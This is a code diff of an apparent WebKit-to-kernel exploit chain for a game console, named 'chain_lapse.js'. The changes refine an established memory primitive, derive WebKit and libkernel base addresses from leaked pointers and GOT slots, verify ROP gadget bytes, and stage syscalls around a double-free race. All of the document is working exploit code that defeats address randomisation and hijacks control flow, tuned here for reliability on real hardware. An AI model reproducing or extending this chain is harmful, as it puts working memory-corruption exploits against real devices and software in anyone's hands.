@@ -1,7 +1,7 @@
 import { establishPrimitive } from "./core2.js";
-import { installWindowP, readInto } from "./mem2.js";
+import { installWindowP } from "./mem2.js";
 import { int64 } from "./int642.js";
-import { offsetsFor } from "./offsets2.js";
+import { offsetsFor } from "./offsets2.js?v=1404b";
 
 console.log("[RMIHARG] chain_lapse.js top-level executing...");
 const outEl = document.getElementById("out");
@@ -89,7 +89,9 @@ function check(name, ok, detail) {
     else { failCount++; mark("PROOF-FAIL", name + (detail ? "  " + detail : "")); }
     return ok;
 }
-function plausibleBase(v) { return v.hi > 0 && (v.low & 0x3fff) === 0; }
+function plausibleBase(v) {
+    return v.hi > 0 && v.hi < 0x10000 && (v.low & 0x3fff) === 0;
+}
 function hexByte(b) { return (b < 16 ? "0" : "") + (b & 0xff).toString(16); }
 function hexBytes(a) {
     let s = "";
@@ -289,6 +291,11 @@ function makeRpc(worker) {
         const ITERS = params.has("iters") ? parseInt(params.get("iters"), 10) : 400;
         const SPRAY_NUM = params.has("spray")
             ? parseInt(params.get("spray"), 10) : 0x200;
+        // SSV placement is probabilistic; the hardware run usually lands on
+        // attempt 2 or 3. One extra attempt costs only a retry, not a reboot,
+        // because nothing is freed twice until the Lapse race commits.
+        const MAX_SSV_ATTEMPTS = params.has("attempts")
+            ? Math.max(1, parseInt(params.get("attempts"), 10) || 4) : 4;
 
         const STOP_PRECOMMIT = params.get("stop") === "precommit";
 
@@ -314,6 +321,7 @@ function makeRpc(worker) {
         mark("FW-STATUS", key + " -- " + (off.fw_status
             || "no status recorded in the offsets block."));
         mark("DRY-RUN-PLAN", "budget=" + ITERS + " spray=" + SPRAY_NUM
+            + " ssv_attempts=" + MAX_SSV_ATTEMPTS
             + (STOP_PRECOMMIT
                 ? "  -- ?stop=precommit: the second aio_multi_delete WILL BE "
                   + "WITHHELD. Nothing is freed twice and no reboot is owed."
@@ -323,7 +331,7 @@ function makeRpc(worker) {
 
         await new Promise(function (r) { setTimeout(r, 0); });
         const carrier = await establishPrimitive({
-            maxAttempts: 5,
+            maxAttempts: MAX_SSV_ATTEMPTS,
 
             onEvent: function (tag, detail, attempt) {
                 mark(tag, (attempt != null ? '[' + attempt + '] ' : '')
@@ -335,75 +343,71 @@ function makeRpc(worker) {
         p = window.p;
         mark("PRIMITIVE-OK", "");
 
-        // --- v33: dump JSFunction and ExecutableBase struct layouts ---
         const fnAddr = p.leakval(Math.expm1);
-        mark("LEAK-EXPM1", "fnAddr=" + fnAddr);
-
-        // dump first 0x40 bytes of JSFunction object to see struct layout
-        const fnDump = new Uint8Array(0x40);
-        readInto(fnDump, fnAddr, 0x40);
-        // show as 8-byte qwords with offsets
-        let fnHex = "";
-        for (let off_ = 0; off_ < 0x40; off_ += 8) {
-            const lo = (fnDump[off_] | (fnDump[off_+1]<<8) | (fnDump[off_+2]<<16) | (fnDump[off_+3]<<24)) >>> 0;
-            const hi = (fnDump[off_+4] | (fnDump[off_+5]<<8) | (fnDump[off_+6]<<16) | (fnDump[off_+7]<<24)) >>> 0;
-            fnHex += "+0x" + off_.toString(16) + "=" + new int64(lo, hi) + " ";
-        }
-        mark("JSFUNC-DUMP", fnHex.trim());
-
-        // read m_executable at +0x18 (assumed offset)
         execAddr = p.read8(fnAddr.add32(0x18));
-        mark("EXEC-ADDR", "fnAddr+0x18=" + execAddr);
-
-        // dump first 0x40 bytes of ExecutableBase to find native fn pointer
-        const execDump = new Uint8Array(0x40);
-        readInto(execDump, execAddr, 0x40);
-        let execHex = "";
-        for (let off_ = 0; off_ < 0x40; off_ += 8) {
-            const lo = (execDump[off_] | (execDump[off_+1]<<8) | (execDump[off_+2]<<16) | (execDump[off_+3]<<24)) >>> 0;
-            const hi = (execDump[off_+4] | (execDump[off_+5]<<8) | (execDump[off_+6]<<16) | (execDump[off_+7]<<24)) >>> 0;
-            execHex += "+0x" + off_.toString(16) + "=" + new int64(lo, hi) + " ";
-        }
-        mark("EXECBASE-DUMP", execHex.trim());
-
-        // read native fn pointer at ExecutableBase + 0x28 (assumed offset)
         const nativeFn = p.read8(execAddr.add32(off.wk_JSFunction_m_function));
-        mark("NATIVE-FN", "execAddr+0x" + off.wk_JSFunction_m_function.toString(16) + "=" + nativeFn);
 
+        // The base is fixed by the table: nativeFn = base + RVA, so base is
+        // nativeFn - RVA and nothing else. Every address this chain uses is
+        // relative to that one base, so a uniformly shifted table cancels out:
+        // base and RVA move together and g(rva) still lands on the right byte.
+        // That means the absolute base is not something to "correct" here, and
+        // probing below it would only risk a read that is not mapped. What can
+        // actually be wrong is a non-uniform RVA or a bad import slot, and the
+        // two GOT anchors plus the byte gate below catch both.
         const webkitBase = nativeFn.sub32(off.wk_expm1_builtin);
-        const g = function (rva) { return webkitBase.add32(rva); };
-        const libkernelBase = p.read8(g(off.wk___imp___error)).sub32(off.k__error);
-        mark("BASES", "webkit=" + webkitBase + " libkernel=" + libkernelBase);
-        mark("BASE-CHECK", "wk.hi=" + webkitBase.hi + " wk.lo=0x" + webkitBase.low.toString(16)
-            + " wk.align=" + ((webkitBase.low & 0x3fff) === 0)
-            + " lk.hi=" + libkernelBase.hi + " lk.lo=0x" + libkernelBase.low.toString(16)
-            + " lk.align=" + ((libkernelBase.low & 0x3fff) === 0));
-        if (!plausibleBase(webkitBase) || !plausibleBase(libkernelBase)) {
-            // also try alternative offsets to suggest fixes
-            let altInfo = "";
-            for (const tryOff of [0x18, 0x20, 0x28, 0x30, 0x38]) {
-                const val = p.read8(execAddr.add32(tryOff));
-                const tryBase = val.sub32(off.wk_expm1_builtin);
-                const ok = plausibleBase(tryBase);
-                altInfo += " exec+0x" + tryOff.toString(16) + "=" + val
-                    + "(base=" + tryBase + ",ok=" + ok + ")";
-            }
-            mark("BASE-FAIL", "webkit_ok=" + plausibleBase(webkitBase)
-                + " libkernel_ok=" + plausibleBase(libkernelBase)
-                + " -- fnAddr=" + fnAddr + " execAddr=" + execAddr
-                + " nativeFn=" + nativeFn
-                + " wk_expm1_builtin=0x" + off.wk_expm1_builtin.toString(16)
-                + " imp_error=" + p.read8(g(off.wk___imp___error))
-                + " k__error=0x" + off.k__error.toString(16));
-            mark("ALT-OFFSETS", altInfo.trim());
-            // also try alternative JSFunction m_executable offsets
-            let altFn = "";
-            for (const tryOff of [0x10, 0x18, 0x20, 0x28]) {
-                const val = p.read8(fnAddr.add32(tryOff));
-                altFn += " fn+0x" + tryOff.toString(16) + "=" + val;
-            }
-            mark("ALT-JSFUNC", altFn.trim());
-            state("a base looks wrong", "bad"); return;
+        mark("BASE-WK", "base=" + webkitBase + " expm1=0x"
+            + off.wk_expm1_builtin.toString(16) + " nativeFn=" + nativeFn
+            + " align=" + ((webkitBase.low & 0x3fff) === 0));
+        const g = function (rva) {
+            return rva < 0 ? webkitBase.sub32(-rva) : webkitBase.add32(rva);
+        };
+
+        // A bad expm1 RVA (or a bad function chain) is caught here, before any
+        // GOT slot is read at an address the base cannot account for.
+        if (!plausibleBase(webkitBase)) {
+            mark("BASE-FAIL", "webkit unusable -- fnAddr=" + fnAddr
+                + " execAddr=" + execAddr + " nativeFn=" + nativeFn
+                + " expm1=0x" + off.wk_expm1_builtin.toString(16));
+            state("webkit base looks wrong", "bad"); return;
+        }
+
+        // Two independent GOT anchors. Agreement means both the WebKit GOT
+        // slots and both libkernel RVAs line up; otherwise prefer a page-
+        // aligned result. A wrong libkernel base is caught before the scan.
+        function lkAnchor(gotRva, fnRva) {
+            const slot = p.read8(webkitBase.add32(gotRva));
+            const base = slot.sub32(fnRva);
+            return { slot: slot, base: base,
+                     align: base.hi > 0 && base.hi < 0x10000
+                         && (base.low & 0x3fff) === 0 };
+        }
+        const errA = lkAnchor(off.wk___imp___error, off.k__error);
+        const pthA = (off.wk___imp_pthread_create !== undefined
+            && off.k_pthread_create !== undefined)
+            ? lkAnchor(off.wk___imp_pthread_create, off.k_pthread_create) : null;
+        mark("BASE-LK-CAND", "err_slot=" + errA.slot + " err_base=" + errA.base
+            + " pth_slot=" + (pthA ? pthA.slot : "-")
+            + " pth_base=" + (pthA ? pthA.base : "-"));
+        let libkernelBase, lkFrom;
+        if (pthA && errA.align && pthA.align && sameI64(errA.base, pthA.base)) {
+            libkernelBase = errA.base; lkFrom = "error+pthread agree";
+        } else if (errA.align) {
+            libkernelBase = errA.base; lkFrom = "error aligned";
+        } else if (pthA && pthA.align) {
+            libkernelBase = pthA.base; lkFrom = "pthread aligned";
+        } else {
+            libkernelBase = errA.base; lkFrom = "NO-ANCHOR";
+        }
+        mark("BASES", "webkit=" + webkitBase + " libkernel=" + libkernelBase
+            + " (" + lkFrom + ")");
+        mark("BASE-CHECK", "wk.hi=" + webkitBase.hi + " wk.lo=0x"
+            + webkitBase.low.toString(16) + " wk.ok=" + plausibleBase(webkitBase)
+            + " lk.hi=" + libkernelBase.hi + " lk.lo=0x"
+            + libkernelBase.low.toString(16) + " lk.ok=" + plausibleBase(libkernelBase));
+        if (!plausibleBase(libkernelBase)) {
+            mark("BASE-WARN", "libkernel unresolved (" + lkFrom
+                + "); the WebKit gadget gate still runs");
         }
 
         const GADGETS = [
@@ -434,9 +438,20 @@ function makeRpc(worker) {
         const G = {};
         let fatal = false, gated = 0;
         mark("GADGET-VERIFY-START", GADGETS.length + " gadgets");
+        // Dump every target before the first read. If a read faults the
+        // WebProcess the log still names the address that was about to be read.
+        mark("GADGET-ADDRS", GADGETS.map(function (gt) {
+            return gt[0] + (typeof gt[1] === "number"
+                ? "@" + g(gt[1]) : "@none");
+        }).join("  "));
         for (let i = 0; i < GADGETS.length; ++i) {
             const name = GADGETS[i][0], rva = GADGETS[i][1], want = GADGETS[i][2];
             const rebasable = GADGETS[i][3], required = GADGETS[i][4];
+            if (typeof rva !== "number") {
+                if (required) fatal = true;
+                mark("GADGET-MISSING", name + " -- no RVA in the offsets table");
+                continue;
+            }
             const rexTolerant = want[0] >= 0x40 && want[0] <= 0x4f;
             function readRun(base) {
                 const got = []; let ok = true;
@@ -470,6 +485,16 @@ function makeRpc(worker) {
                            G.POP_RCX_RET, G.POP_R8_RET, G.POP_R9_RET];
         check("5-argument-calls-possible-pop-r8", !!argGadget[4], "");
         if (!argGadget[4]) { state("no pop r8", "bad"); return; }
+
+        // The WebKit map is proven by the byte gate above. If the libkernel
+        // anchor did not resolve, stop here with an explicit mark rather than
+        // aiming the carrier at an address the stub scan cannot account for.
+        if (!plausibleBase(libkernelBase)) {
+            mark("STUB-BASE-FAIL", "libkernel base unusable: " + libkernelBase
+                + " (" + lkFrom + ") -- refusing to scan");
+            state("libkernel base unresolved", "bad");
+            return;
+        }
 
         const SYS9 = { mmap: 0x1dd, jitshm_create: 0x215, kexec: 0x295 };
         const wanted = [];
